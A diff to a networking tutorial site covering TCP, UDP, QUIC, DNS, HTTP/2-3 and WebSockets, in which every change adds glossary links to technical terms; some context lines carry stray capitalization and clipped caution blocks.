 - **BtlBw (Bottleneck Bandwidth):** The maximum delivery rate observed.
@@ -3604,7 +3604,7 @@ Congestion control similar to TCP, but with several improvements:
 4. **User-space implementation.** QUIC is implemented in user space (not in the kernel), allowing
    faster iteration and deployment without kernel upgrades. This is particularly important for
    protocol evolution.
-5. **Built-in encryption.** All QUIC packets are encrypted (using TLS 1.3), preventing middlebox
+5. **Built-in [encryption](/glossary/).** All QUIC packets are encrypted (using TLS 1.3), preventing middlebox
    interference. TCP headers are in plaintext, which has led to middleboxes "optimizing" TCP in ways
    that break protocol evolution.
 
@@ -3629,7 +3629,7 @@ Table.
    is full, new SYNs are dropped. The cache can be much larger than the full TCB cache because
    half-open connections require less state.
 
-3. **SYN proxy:** A firewall completes the three-way handshake on behalf of the server and only
+3. **SYN proxy:** A [firewall](/glossary/) completes the three-way handshake on behalf of the server and only
    forwards the connection after it is established. This protects the server from SYN floods but
    requires the firewall to maintain state for half-open connections.
 
@@ -3703,7 +3703,7 @@ sysctl net.ipv4.tcp_retries2            # 15 (retries for established connection
 6. **Firewalls dropping ICMP.** Path MTU Discovery relies on ICMP "Fragmentation Needed" messages.
    If a firewall drops all ICMP, TCP connections that send packets larger than the path MTU will
    hang (the sender never learns it needs to reduce the segment size). This is the classic "black
-   hole router" problem. Allow ICMP type 3 (Destination Unreachable) code 4 (Fragmentation Needed)
+   hole [router](/glossary/)" problem. Allow ICMP type 3 (Destination Unreachable) code 4 (Fragmentation Needed)
    through your firewall.
 
 7. **NAT and connection tracking.** NAT devices maintain per-connection state. High connection rates
@@ -3776,7 +3776,7 @@ URL: https://networking.wyattau.com/03-tcp-udp/tcp-state-machine/
 ## Overview
 
 The TCP connection state machine (defined in RFC 793, with updates in RFC 1122) is one of the most
-Precisely specified protocol behaviors in all of networking. Every TCP endpoint transitions through
+Precisely specified [protocol](/glossary/) behaviors in all of networking. Every TCP endpoint transitions through
 Defined states as connections are established, used, and torn down. Understanding these states is
 Essential for troubleshooting connection issues, writing robust network software, and operating
 High-performance servers.
@@ -3870,7 +3870,7 @@ State: LISTEN
 A two-way handshake would be vulnerable to stale duplicate SYNs from old connections. Consider:
 
 1. Client sends SYN (seq=1000). Network delay causes it to arrive late.
-2. Client times out, sends new SYN (seq=3000). Server responds, connection established.
+2. Client times out, sends new SYN (seq=3000). [Server](/glossary/) responds, connection established.
 3. Data exchanged, connection closed.
 4. The stale SYN (seq=1000) finally arrives. Server creates a half-open connection.
 5. Client receives SYN+ACK for a connection it never intended, sends RST.
@@ -3959,7 +3959,7 @@ ss -tan state fin-wait-2 | wc -l
 
 :::caution
 Side of the connection. This is a client application bug (not calling `close()` or `shutdown()`) or
-a firewall silently dropping the peer's FIN.
+a [firewall](/glossary/) silently dropping the peer's FIN.
 
 ## Simultaneous Open
 
@@ -4134,7 +4134,7 @@ Mitigations:
 
 - **Sequence number randomization** (RFC 6528) makes guessing ISNs infeasible
 - **TCP MD5 signatures** (RFC 2385) authenticate segments between BGP peers
-- **TCP-AO** (RFC 5925) provides a more modern authentication mechanism
+- **TCP-AO** (RFC 5925) provides a more modern [authentication](/glossary/) mechanism
 - **Firewall filtering** that drops unexpected RSTs from outside the connection path
 
 ### RST in LISTEN State
@@ -4157,7 +4157,7 @@ Side does not. Common causes:
    it. When the network recovers, the sender still thinks the connection is alive.
 2. **Application crash without close.** The crashed side's kernel does not send FIN. The other side
    has an open connection to nowhere.
-3. **Firewall dropping FIN.** A stateful firewall drops the FIN packet, leaving one side in
+3. **Firewall dropping FIN.** A stateful firewall drops the FIN [packet](/glossary/), leaving one side in
    ESTABLISHED and the other in CLOSE_WAIT or LAST_ACK.
 
 ### Detecting Half-Open Connections
@@ -4357,7 +4357,7 @@ watch -n 1 'ss -tan sport = :8080 | wc -l'
 ### Window Scaling (RFC 7323)
 
 Without window scaling, the TCP receive window is limited to 65,535 bytes (16-bit field). On
-High-bandwidth, high-latency links, this severely limits throughput.
+High-[bandwidth](/glossary/), high-[latency](/glossary/) links, this severely limits [throughput](/glossary/).
 
 The bandwidth-delay product determines the optimal window size:
 
@@ -4408,7 +4408,7 @@ sysctl net.ipv4.tcp_sack
 ### MPTCP (Multipath TCP, RFC 8684)
 
 MPTCP allows a single TCP connection to use multiple paths simultaneously. This is useful for mobile
-Devices that switch between WiFi and cellular, or servers with multiple network interfaces.
+Devices that [switch](/glossary/) between WiFi and cellular, or servers with multiple network interfaces.
 
 Key features:
 
@@ -4621,13 +4621,13 @@ URL: https://networking.wyattau.com/03-tcp-udp/udp-deep-dive/
 
 ## Overview
 
-UDP (User Datagram Protocol, RFC 768) is the simplest transport-layer protocol in the TCP/IP suite:
+UDP (User Datagram [Protocol](/glossary/), RFC 768) is the simplest transport-layer protocol in the TCP/IP suite:
 An 8-byte header, no handshake, no state, no guarantees. Despite (or because of) this simplicity,
-UDP is the foundation for some of the most critical and high-performance protocols on the Internet.
+UDP is the foundation for some of the most critical and high-performance protocols on the [Internet](/glossary/).
 DNS, DHCP, NTP, SNMP, streaming media, gaming, VPNs, and QUIC all ride on UDP.
 
 This document dissects UDP internals, explains when and why UDP is the right choice, covers
-Broadcast and multicast, and examines the reliability patterns that UDP-based protocols implement at
+[Broadcast](/glossary/) and multicast, and examines the reliability patterns that UDP-based protocols implement at
 the application layer.
 
 ## UDP Header Structure
@@ -4653,7 +4653,7 @@ The UDP header is exactly 8 bytes -- the minimum of any transport protocol:
 | Source Port      | 16   | Optional. Identifies the sender. Zero means "not specified."                        |
 | Destination Port | 16   | Required. Identifies the intended receiver.                                         |
 | Length           | 16   | Total UDP datagram length: header (8) + data. Minimum 8. Maximum 65535.             |
-| Checksum         | 16   | Coverage includes pseudo-header + UDP header + data. Zero = "no check" (IPv4 only). |
+| Checksum         | 16   | Coverage includes pseudo-header + UDP header + data. Zero = "no check" ([IPv4](/glossary/) only). |
 
 </div>
 
@@ -4669,8 +4669,8 @@ defined by `net.ipv4.ip_local_port_range` (default: 32768-60999 on Linux).
 ### Maximum Datagram Size
 
 The Length field is 16 bits, so the maximum UDP datagram is 65,535 bytes. Subtracting the 8-byte
-Header gives a maximum payload of 65,527 bytes. However, IP fragmentation limits the practical
-Maximum to the path MTU minus IP and UDP headers ( 1472 bytes over standard Ethernet).
+Header gives a maximum [payload](/glossary/) of 65,527 bytes. However, IP fragmentation limits the practical
+Maximum to the path MTU minus IP and UDP headers ( 1472 bytes over standard [Ethernet](/glossary/)).
 
 ```bash
 ## View current UDP buffer sizes
@@ -4712,7 +4712,7 @@ Length is odd, a zero byte is appended for computation purposes only.
 +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
 ```
 
-**IPv6 pseudo-header:**
+**[IPv6](/glossary/) pseudo-header:**
 
 ```
  0                   1                   2                   3
@@ -4771,11 +4771,11 @@ grep UDP-LITE /proc/net/protocols
 ### DNS (Port 53)
 
 DNS uses UDP for queries and responses under 512 bytes (originally; EDNS0 extends this). If the
-Response exceeds the limit, the server sets the TC (Truncation) bit, and the client retries over
+Response exceeds the limit, the [server](/glossary/) sets the TC (Truncation) bit, and the client retries over
 TCP.
 
 Why UDP: DNS queries are small, a single request-response pair, and the overhead of TCP's three-way
-Handshake (3 packets) would exceed the query itself (1 packet). UDP gets the answer in one round
+Handshake (3 packets) would exceed the query itself (1 [packet](/glossary/)). UDP gets the answer in one round
 Trip instead of three.
 
 ### DHCP (Ports 67/68)
@@ -4785,7 +4785,7 @@ Connection. The client sends from 0.0.0.0:68 to 255.255.255.255:67 (broadcast).
 
 ### NTP (Port 123)
 
-NTP uses UDP because time synchronization requires low-latency, lightweight exchanges. A single NTP
+NTP uses UDP because time synchronization requires low-[latency](/glossary/), lightweight exchanges. A single NTP
 Packet is 48 bytes. TCP's handshake would add 100ms+ of latency on a WAN link, directly degrading
 Time accuracy.
 
@@ -4812,7 +4812,7 @@ Multiplayer games use UDP because:
 - Game state updates are small and frequent (20-60 ticks per second)
 - Old state updates are irrelevant (you want the latest position, not the position from 50ms ago)
 - TCP's head-of-line blocking means one lost packet delays all subsequent packets
-- Application-level interpolation and prediction handle packet loss gracefully
+- Application-level interpolation and prediction handle [packet loss](/glossary/) gracefully
 
 ### QUIC (Port 443)
 
@@ -4858,14 +4858,14 @@ Every subnet has a broadcast address: the last address in the subnet (all host b
 `10.0.0.0/24`. The broadcast is `10.0.0.255`. For `10.0.0.0/23`. The broadcast is `10.0.1.255`.
 
 :::caution
-`net.ipv4.icmp_echo_ignore_broadcasts=1`. Do not rely on ping to test broadcast reachability.
+`net.ipv4.icmp_echo_ignore_broadcasts=1`. Do not rely on [ping](/glossary/) to test broadcast reachability.
 
 ## Multicast
 
 ### Overview
 
 Multicast delivers packets to a group of interested receivers rather than all hosts (broadcast) or a
-Single host (unicast). The sender transmits once, and the network replicates the packet only where
+Single host ([unicast](/glossary/)). The sender transmits once, and the network replicates the packet only where
 Needed.
 
 ### Multicast Address Ranges
@@ -4891,7 +4891,7 @@ Needed.
 
 ### IGMP (Internet Group Management Protocol)
 
-IGMP (RFC 3376, IGMPv3) is how hosts signal multicast group membership to their local router.
+IGMP (RFC 3376, IGMPv3) is how hosts signal multicast group membership to their local [router](/glossary/).
 
 ```
 Host                          Router
@@ -5015,7 +5015,7 @@ Fragmentation is especially problematic for UDP because:
 
 1. **No retransmission.** TCP retransmits lost segments; UDP does not. A single lost fragment means
    a lost datagram.
-2. **Firewall interference.** Many firewalls drop fragments or only inspect the first fragment.
+2. **[Firewall](/glossary/) interference.** Many firewalls drop fragments or only inspect the first fragment.
    Non-first fragments lack the UDP header, so stateful firewalls cannot match them to a connection.
 3. **Performance.** Fragmentation and reassembly consume CPU and memory on both endpoints and
    intermediate routers.
@@ -5046,7 +5046,7 @@ Large ones. Use TCP MSS clamping or UDP packet size limits as a workaround.
 
 ### The Problem
 
-NAT (Network Address Translation) maps internal IP:port pairs to external IP:port pairs. For TCP,
+[NAT (Network Address Translation)](/glossary/) maps internal IP:port pairs to external IP:port pairs. For TCP,
 The NAT tracks the connection state (SYN, ESTABLISHED, FIN) and creates a mapping when the SYN is
 Seen. For UDP, there is no handshake, so the NAT must heuristically create a mapping when it sees
 the first outbound datagram.
@@ -5114,7 +5114,7 @@ The connection ID remains the same, and the connection survives.
 ### 0-RTT
 
 On repeat connections, QUIC can send application data in the first flight (0-RTT). The client uses a
-Cached session ticket from a previous connection to derive the encryption keys immediately, without
+Cached session ticket from a previous connection to derive the [encryption](/glossary/) keys immediately, without
 Waiting for the server's handshake response.
 :::
 
@@ -5153,7 +5153,7 @@ Use this decision tree:
 - File transfers (reliability is non-negotiable)
 - HTTP/1.1 and HTTP/2 (web traffic)
 - Database connections (PostgreSQL, MySQL, Redis)
-- SSH (secure shell)
+- [SSH (secure shell)](/glossary/)
 - Email (SMTP, IMAP)
 - API calls (REST, gRPC over TCP)
 
@@ -5495,7 +5495,7 @@ URL: https://networking.wyattau.com/04-dns/dns/
 
 ## Overview
 
-The Domain Name System (DNS) is the Internet's hierarchical, distributed database that maps
+The Domain Name System (DNS) is the [Internet](/glossary/)'s hierarchical, distributed database that maps
 Human-readable names to IP addresses and other resource data. DNS is arguably the most critical
 Infrastructure service on the Internet -- virtually every application depends on name resolution to
 Function. When DNS fails, everything fails.
@@ -5506,7 +5506,7 @@ Distributed manually.
 
 ## DNS Hierarchy
 
-DNS is organized as a tree structure with the root at the top. Each node in the tree is called a
+DNS is organized as a tree structure with the root at the top. Each [node](/glossary/) in the tree is called a
 **domain** and can have zero or more **child domains**.
 
 ```mermaid
@@ -5537,7 +5537,7 @@ graph TD
 ### Domain Levels
 
 - **Root zone (`.`):** The top of the hierarchy. Managed by ICANN. Operated by 13 logical root
-  server networks (A through M), implemented as anycast clusters with over 1,700 server instances
+  [server](/glossary/) networks (A through M), implemented as anycast clusters with over 1,700 server instances
   worldwide.
 - **Top-Level Domains (TLDs):** Directly below the root. Includes generic TLDs (`.com`, `.org`
   `.net`, `.dev`) and country-code TLDs (`.uk`, `.de`, `.jp`, `.au`).
@@ -5567,7 +5567,7 @@ Server networks (A-M), each identified by a letter and an IP address:
 
 <div class="table-wrap">
 
-| Letter | Operator | IPv4          | IPv6                |
+| Letter | Operator | [IPv4](/glossary/)          | [IPv6](/glossary/)                |
 | ------ | -------- | ------------- | ------------------- |
 | A      | Verisign | 198.41.0.4    | 2001:503:ba3e::2:30 |
 | B      | USC/ISI  | 199.9.14.201  | 2001:478:65::53     |
@@ -5699,7 +5699,7 @@ Note the reversed octets -- IPv4 reverse DNS uses the `in-addr.arpa` domain with
 Order because DNS reads labels left-to-right but IP addresses are written
 most-significant-octet-first.
 
-**CAA (Certification Authority Authorization, RFC 6844):** Specifies which certificate authorities
+**CAA (Certification Authority [Authorization](/glossary/), RFC 6844):** Specifies which certificate authorities
 Are allowed to issue certificates for the domain.
 
 ```
@@ -5849,7 +5849,7 @@ Traffic separately from HTTPS.
 | Criterion           | DoH                            | DoT                          |
 | ------------------- | ------------------------------ | ---------------------------- |
 | Port                | 443                            | 853                          |
-| Protocol            | HTTPS (HTTP/2)                 | TLS over TCP                 |
+| [Protocol](/glossary/)            | HTTPS (HTTP/2)                 | TLS over TCP                 |
 | Identifiability     | Blends with HTTPS traffic      | Dedicated port, identifiable |
 | Privacy             | High (blends with web traffic) | High (encrypted)             |
 | Corporate filtering | Harder to filter               | Easier to filter             |
@@ -5954,7 +5954,7 @@ Reverse DNS is important for:
   (PTR = forward hostname).
 - **Logging and forensics:** Logs showing IP addresses are more useful with reverse DNS to identify
   the source.
-- **Trust verification:** SSH, TLS, and some authentication systems use reverse DNS verification.
+- **Trust verification:** SSH, TLS, and some [authentication](/glossary/) systems use reverse DNS verification.
 
 ## DNS Servers
 
@@ -6043,7 +6043,7 @@ Servers, configure them via `systemd-resolved` or NetworkManager.
    to signatures.
 
 6. **EDNS0 and DNSSEC response size.** EDNS0 advertises a larger UDP buffer size ( 4096 bytes). If a
-   middlebox (firewall, NAT) drops UDP packets larger than 512 bytes, DNSSEC validation fails
+   middlebox ([firewall](/glossary/), NAT) drops UDP packets larger than 512 bytes, DNSSEC validation fails
    silently. Test with `dig +dnssec example.com` and verify the response size.
 
 7. **Split-horizon DNS complexity.** Split-horizon (split-view) DNS returns different answers
@@ -6353,13 +6353,13 @@ URL: https://networking.wyattau.com/04-dns/dns-architecture/
 
 ## Overview
 
-DNS infrastructure is the backbone of Internet naming. Beyond the recursive resolution process
+DNS infrastructure is the backbone of [Internet](/glossary/) naming. Beyond the recursive resolution process
 Covered in the DNS fundamentals document, this deep dive covers the operational side: how zones are
 Managed, how delegation works, how DNSSEC provides authenticity, how anycast enables global scale,
 And how enterprise DNS is designed for reliability and security.
 
 Understanding DNS architecture is critical for systems engineers because virtually every service
-Depends on DNS. When DNS fails, everything fails -- websites, APIs, email, authentication, service
+Depends on DNS. When DNS fails, everything fails -- websites, APIs, email, [authentication](/glossary/), service
 Discovery, container orchestration.
 
 ## DNS Infrastructure Components
@@ -6371,7 +6371,7 @@ Individuals). Examples: GoDaddy, Namecheap, Cloudflare Registrar, AWS Route 53. 
 Interface is where you:
 
 - Register a domain name
-- Set name server records (delegation)
+- Set name [server](/glossary/) records (delegation)
 - Manage WHOIS contact information
 - Configure DNSSEC signing (DS records at the parent)
 
@@ -6419,7 +6419,7 @@ Served by 13 logical root server networks (A through M) operated by different or
 
 </div>
 
-The "13" is a historical limit from the original DNS specification (UDP packet size constraints).
+The "13" is a historical limit from the original DNS specification (UDP [packet](/glossary/) size constraints).
 Today, each logical root server is deployed as an anycast cluster with dozens to hundreds of
 Physical instances.
 
@@ -6547,7 +6547,7 @@ A lame delegation occurs when the parent zone's NS records point to name servers
 Authoritative for the child zone. Causes:
 
 - The child's name servers are not configured to serve the zone
-- The child's name servers are unreachable (firewall, network issue)
+- The child's name servers are unreachable ([firewall](/glossary/), network issue)
 - The parent's NS records are stale (zone migration incomplete)
 
 ```bash
@@ -6677,7 +6677,7 @@ Client in Tokyo           Client in London
 All 13 root server operators use anycast. The a-root (198.41.0.4) has over 100 instances worldwide.
 This provides:
 
-- **Latency reduction:** Queries are answered by the closest instance ( under 50ms)
+- **[Latency](/glossary/) reduction:** Queries are answered by the closest instance ( under 50ms)
 - **Availability:** If one instance fails, BGP withdraws the route and traffic goes to the next
   closest
 - **DDoS resilience:** Attack traffic is distributed across all instances
@@ -7021,7 +7021,7 @@ Datacenters, on at least 2 different networks.
 
 Many services (email servers, SSH, some APIs) check reverse DNS. If your server's IP does not have a
 PTR record pointing back to your domain, email may be rejected as spam, and SSH connections may be
-Slow (reverse DNS lookup timeout).
+Slow (reverse [DNS lookup](/glossary/) timeout).
 
 ```bash
 # Check reverse DNS
@@ -7141,7 +7141,7 @@ server:
 
 ### ECS (EDNS Client Subnet, RFC 7871)
 
-ECS allows the recursive resolver to pass the client's subnet ( /24 for IPv4, /56 for IPv6) To the
+ECS allows the recursive resolver to pass the client's subnet ( /24 for [IPv4](/glossary/), /56 for [IPv6](/glossary/)) To the
 authoritative server. This enables geo-DNS and CDN routing to the nearest server based on the
 Client's location, not the resolver's location.
 
@@ -7217,7 +7217,7 @@ DNS architecture is like a hierarchical phone directory system. The root server 
 
 - [DNS](/04-dns/dns/) - Foundational DNS concepts including record types, resolution process, and domain hierarchy
 - [TCP and UDP](/03-tcp-udp/tcp-and-udp/) - Transport protocols that carry DNS queries between resolvers and authoritative servers
-- [HTTP](/05-http-https/http/) - Application protocol that relies on DNS for hostname resolution before establishing connections
+- [HTTP](/05-http-https/http/) - Application [protocol](/glossary/) that relies on DNS for hostname resolution before establishing connections
 :::
 
 ---
@@ -7225,7 +7225,7 @@ DNS architecture is like a hierarchical phone directory system. The root server 
 ## Index
 URL: https://networking.wyattau.com/04-dns/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Dns
 
@@ -7296,10 +7296,10 @@ URL: https://networking.wyattau.com/05-http-https/http/
 
 ## Overview
 
-HTTP (Hypertext Transfer Protocol) is the application-layer protocol that powers the World Wide Web.
+[HTTP (Hypertext Transfer Protocol)](/glossary/) is the application-layer [protocol](/glossary/) that powers the World Wide Web.
 Originally designed for retrieving hypertext documents (RFC 1945, HTTP/1.0 in 1996), it has evolved
 into a general-purpose application protocol used for APIs, streaming, IoT communication, and
-Virtually every client-server interaction on the Internet.
+Virtually every client-[server](/glossary/) interaction on the [Internet](/glossary/).
 
 This section covers HTTP/1.1 (RFC 9112), HTTP/2 (RFC 9113), HTTP/3 (RFC 9114), and the practical
 Aspects of deploying and debugging HTTP-based services.
@@ -7330,7 +7330,7 @@ HTTP defines methods that indicate the desired action on a resource:
 
 </div>
 
-**Idempotent:** Repeating the request produces the same result. `PUT /users/1` with the same payload
+**Idempotent:** Repeating the request produces the same result. `PUT /users/1` with the same [payload](/glossary/)
 Creates or replaces user 1 -- calling it multiple times has the same effect. `POST /users` creates a
 New user each time.
 
@@ -7402,7 +7402,7 @@ Redirect a POST request, use 307/308 unless you explicitly want the method chang
 | Code | Meaning                | Use Case                                 |
 | ---- | ---------------------- | ---------------------------------------- |
 | 400  | Bad Request            | Malformed request syntax                 |
-| 401  | Unauthorized           | Authentication required                  |
+| 401  | Unauthorized           | [Authentication](/glossary/) required                  |
 | 403  | Forbidden              | Authenticated but not authorized         |
 | 404  | Not Found              | Resource does not exist                  |
 | 405  | Method Not Allowed     | Method not supported for this resource   |
@@ -7422,7 +7422,7 @@ Redirect a POST request, use 307/308 unless you explicitly want the method chang
 | Code | Meaning               | Use Case                                     |
 | ---- | --------------------- | -------------------------------------------- |
 | 500  | Internal Server Error | Unhandled server exception                   |
-| 502  | Bad Gateway           | Upstream server returned an invalid response |
+| 502  | Bad [Gateway](/glossary/)           | Upstream server returned an invalid response |
 | 503  | Service Unavailable   | Server overloaded or in maintenance          |
 | 504  | Gateway Timeout       | Upstream server did not respond in time      |
 | 507  | Insufficient Storage  | Server cannot store the representation       |
@@ -7509,7 +7509,7 @@ pedia\r\n
 \r\n
 ```
 
-Each chunk starts with its size in hexadecimal, followed by `\r\n`. The data, and `\r\n`. A Zero-size
+Each chunk starts with its size in [hexadecimal](/glossary/), followed by `\r\n`. The data, and `\r\n`. A Zero-size
 chunk terminates the transfer.
 
 ### HTTP/1.1 Limitations
@@ -7544,7 +7544,7 @@ Types:
 | RST_STREAM    | Aborts a stream                                                |
 | SETTINGS      | Configures connection parameters                               |
 | PUSH_PROMISE  | Server push notification                                       |
-| PING          | Measures RTT and keepalive                                     |
+| [PING](/glossary/)          | Measures RTT and keepalive                                     |
 | GOAWAY        | Graceful shutdown of the connection                            |
 | WINDOW_UPDATE | Advertises flow control credits                                |
 | CONTINUATION  | Continues a header block that did not fit in one HEADERS frame |
@@ -7609,10 +7609,10 @@ Server: PUSH_PROMISE: GET /script.js
 Server: 200 OK (script.js)
 ```
 
-Server push was intended to reduce latency by pre-loading assets, but it has been largely
+Server push was intended to reduce [latency](/glossary/) by pre-loading assets, but it has been largely
 Deprecated. Chrome removed support for server push in 2022. The issues include:
 
-1. **Cache duplication:** Pushed resources may already be in the browser cache, wasting bandwidth.
+1. **Cache duplication:** Pushed resources may already be in the browser cache, wasting [bandwidth](/glossary/).
 2. **Prioritization complexity:** Pushed resources compete with explicitly requested resources for
    bandwidth.
 3. **Resource management:** Servers can push resources the client does not need.
@@ -7646,12 +7646,12 @@ This is the primary motivation for HTTP/3.
 ## HTTP/3
 
 HTTP/3 (RFC 9114) replaces TCP with QUIC as the transport layer. QUIC is built on UDP and provides
-Reliability, ordering, congestion control, and built-in encryption (TLS 1.3).
+Reliability, ordering, congestion control, and built-in [encryption](/glossary/) (TLS 1.3).
 
 ### Key Improvements over HTTP/2
 
 1. **No TCP head-of-line blocking.** QUIC delivers packets from independent streams independently. A
-   lost packet in stream A does not block delivery of packets in stream B. This is the most
+   lost [packet](/glossary/) in stream A does not block delivery of packets in stream B. This is the most
    significant improvement over HTTP/2.
 
 2. **0-RTT connection establishment.** QUIC combines the transport and TLS handshakes, allowing the
@@ -8289,7 +8289,7 @@ URL: https://networking.wyattau.com/05-http-https/http-2-and-3/
 
 ## Overview
 
-HTTP/2 (RFC 9113) and HTTP/3 (RFC 9114) are the modern versions of the Hypertext Transfer Protocol.
+HTTP/2 (RFC 9113) and HTTP/3 (RFC 9114) are the modern versions of the Hypertext Transfer [Protocol](/glossary/).
 HTTP/2 brought binary framing, multiplexing, and header compression to address the limitations of
 HTTP/1.1. HTTP/3 replaces TCP with QUIC (a UDP-based transport) to eliminate TCP-level head-of-line
 Blocking and enable features like connection migration.
@@ -8321,7 +8321,7 @@ over a single TCP connection, and all communication is split into smaller messag
 
 A stream is a bidirectional flow of frames within a single HTTP/2 connection. Multiple streams are
 Multiplexed over a single TCP connection. Each stream has a unique 31-bit identifier.
-Client-initiated streams use odd numbers; server-initiated streams use even numbers.
+Client-initiated streams use odd numbers; [server](/glossary/)-initiated streams use even numbers.
 
 ```
 Client                                          Server
@@ -8418,7 +8418,7 @@ Client                                          Server
 
 :::caution
 The rationale: caching is more effective (the client can predict what it needs based on the HTML),
-Push is hard to get right (pushing resources the client already has cached wastes bandwidth), and
+Push is hard to get right (pushing resources the client already has cached wastes [bandwidth](/glossary/)), and
 Push complicates the client's cache state. Use `&lt;link rel="preload"&gt;` instead.
 
 ### Stream Priority and Dependencies
@@ -8468,7 +8468,7 @@ The SETTINGS frame configures connection-level parameters:
 | ENABLE_PUSH            | 1         | Server push enabled (0 = disabled)           |
 | MAX_CONCURRENT_STREAMS | unlimited | Maximum concurrent streams per connection    |
 | INITIAL_WINDOW_SIZE    | 65535     | Initial flow control window for new streams  |
-| MAX_FRAME_SIZE         | 16384     | Maximum frame payload size (16384 to 2^24-1) |
+| MAX_FRAME_SIZE         | 16384     | Maximum frame [payload](/glossary/) size (16384 to 2^24-1) |
 | MAX_HEADER_LIST_SIZE   | unlimited | Maximum total header size                    |
 
 </div>
@@ -8492,7 +8492,7 @@ This is the fundamental limitation of HTTP/2. While HTTP/2 eliminates head-of-li
 Streams (a stalled stream does not block other streams), it does not eliminate head-of-line blocking
 at the TCP level.
 
-When a TCP packet is lost, all subsequent TCP segments cannot be delivered to the application until
+When a TCP [packet](/glossary/) is lost, all subsequent TCP segments cannot be delivered to the application until
 the lost packet is retransmitted and arrives in order. This means a single lost packet blocks ALL
 HTTP/2 streams on that connection, even if the lost packet belongs to only one stream.
 
@@ -8510,7 +8510,7 @@ After loss: ALL streams blocked until packet 3 is retransmitted
 (even though streams 3 and 5's data was received)
 ```
 
-This is especially problematic on lossy networks (mobile, satellite) where packet loss rates of 1-5%
+This is especially problematic on lossy networks (mobile, satellite) where [packet loss](/glossary/) rates of 1-5%
 are common. On a 1% loss network, HTTP/2 can perform worse than HTTP/1.1 with multiple connections
 because HTTP/1.1's multiple TCP connections provide independent loss recovery.
 
@@ -8531,7 +8531,7 @@ QUIC (RFC 9000) is a general-purpose transport protocol, not specific to HTTP/3.
 | Property                  | TCP + TLS                | QUIC                     |
 | ------------------------- | ------------------------ | ------------------------ |
 | Transport                 | TCP                      | UDP                      |
-| Encryption                | TLS (separate handshake) | Integrated (TLS 1.3)     |
+| [Encryption](/glossary/)                | TLS (separate handshake) | Integrated (TLS 1.3)     |
 | Handshake                 | 2-3 RTT                  | 1 RTT (0-RTT for repeat) |
 | Head-of-line blocking     | Yes (TCP level)          | No (per-stream recovery) |
 | Connection identification | 4-tuple (IP+port)        | Connection ID            |
@@ -8718,7 +8718,7 @@ All modern browsers support HTTP/3:
 
 ### Latency
 
-HTTP/3's 1-RTT handshake (vs HTTP/2's 2-3 RTT) provides a measurable latency improvement for first
+HTTP/3's 1-RTT handshake (vs HTTP/2's 2-3 RTT) provides a measurable [latency](/glossary/) improvement for first
 Connections. For repeat connections with 0-RTT, the improvement is even more significant.
 
 <div class="table-wrap">
@@ -8733,7 +8733,7 @@ Connections. For repeat connections with 0-RTT, the improvement is even more sig
 
 ### Throughput
 
-HTTP/3 and HTTP/2 have similar throughput on low-loss networks. HTTP/3 is significantly better on
+HTTP/3 and HTTP/2 have similar [throughput](/glossary/) on low-loss networks. HTTP/3 is significantly better on
 Lossy networks (mobile, satellite) due to the elimination of TCP-level HOL blocking.
 
 ### Connection Setup Time
@@ -8914,7 +8914,7 @@ Unsigned integer indicating the window increment.
 
 ### PING (0x6)
 
-A keepalive mechanism. The payload is 8 opaque bytes. The receiver must respond with a PING frame
+A keepalive mechanism. The payload is 8 opaque bytes. The receiver must respond with a [PING](/glossary/) frame
 Containing the same payload. PING frames can be sent by either side at any time.
 
 ### RST_STREAM (0x3)
@@ -9244,7 +9244,7 @@ HTTP/2 is like upgrading from a single-lane road to a multi-lane highway. HTTP/1
 ## Index
 URL: https://networking.wyattau.com/05-http-https/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Http Https
 
@@ -9306,12 +9306,12 @@ URL: https://networking.wyattau.com/05-http-https/websockets/
 
 WebSockets (RFC 6455) provide full-duplex, bidirectional communication over a single TCP connection.
 Unlike HTTP, which follows a request-response model, WebSocket allows either side to send data at
-any time after the connection is established. This makes WebSockets the protocol of choice for
+any time after the connection is established. This makes WebSockets the [protocol](/glossary/) of choice for
 Real-time applications: chat, collaboration, financial tickers, live dashboards, gaming, and IoT
 Device control.
 
 WebSockets start as an HTTP upgrade. The client sends a regular HTTP request with an
-`Upgrade: websocket` header. If the server agrees, it responds with `101 Switching Protocols`And The
+`Upgrade: websocket` header. If the [server](/glossary/) agrees, it responds with `101 Switching Protocols`And The
 connection becomes a WebSocket from that point forward.
 
 ## HTTP Upgrade Handshake
@@ -9420,7 +9420,7 @@ After the handshake, communication uses a binary frame format:
 | FIN                     | 1     | 1 = final frame of message, 0 = more frames follow                               |
 | RSV1, RSV2, RSV3        | 3     | Reserved for extensions. Must be 0 unless an extension is negotiated.            |
 | Opcode                  | 4     | Frame type (see opcodes table)                                                   |
-| MASK                    | 1     | 1 = payload is masked (must be 1 for client-to-server frames)                    |
+| MASK                    | 1     | 1 = [payload](/glossary/) is masked (must be 1 for client-to-server frames)                    |
 | Payload length          | 7     | Length of payload: 0-125 = actual length, 126 = next 2 bytes, 127 = next 8 bytes |
 | Extended payload length | 16/64 | Actual payload length when payload length is 126 or 127                          |
 | Masking key             | 32    | 4-byte key used to unmask the payload (if MASK=1)                                |
@@ -9440,7 +9440,7 @@ Frame 2: FIN=0, opcode=0x0 (continuation), payload="World"
 Frame 3: FIN=1, opcode=0x0 (continuation), payload="!"
 ```
 
-Control frames (ping, pong, close) MUST NOT be fragmented. They must fit in a single frame with
+Control frames ([ping](/glossary/), pong, close) MUST NOT be fragmented. They must fit in a single frame with
 FIN=1.
 
 ## Masking
@@ -9481,7 +9481,7 @@ Verification:
 ```
 
 :::note
-On modern hardware, this is negligible even at high throughput.
+On modern hardware, this is negligible even at high [throughput](/glossary/).
 
 ## Opcodes
 
@@ -9541,7 +9541,7 @@ Standard close codes:
 | 1011 | Internal Error             | Unexpected condition                               |
 | 1012 | Service Restart            | Server restarting                                  |
 | 1013 | Try Again Later            | Server temporarily overloaded                      |
-| 1014 | Bad Gateway                | Server acting as gateway received invalid response |
+| 1014 | Bad [Gateway](/glossary/)                | Server acting as gateway received invalid response |
 | 1015 | TLS Handshake Failure      | Reserved (must not be sent by endpoints)           |
 
 </div>
